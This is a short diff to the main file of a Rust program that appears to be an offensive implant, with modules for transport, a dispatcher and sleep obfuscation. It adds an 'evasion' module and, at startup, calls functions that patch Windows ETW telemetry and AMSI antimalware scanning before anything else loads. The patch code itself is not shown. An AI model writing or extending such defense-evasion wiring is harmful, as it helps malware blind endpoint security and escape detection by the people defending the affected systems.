@@ -22,6 +22,7 @@ mod bench;
 mod transport;
 mod dispatcher;
 pub mod sleep_obf;
+mod evasion;
 
 #[cfg(windows)]
 struct SchedulerPeriodGuard;
@@ -56,6 +57,10 @@ async fn main() {
 }
 
 async fn run_main() -> Result<()> {
+    // Patch OS Telemetry immediately before loading anything else
+    evasion::patch_etw();
+    evasion::patch_amsi();
+
     tracing_subscriber::fmt::init();
 
     let args: Vec<String> = std::env::args().collect();
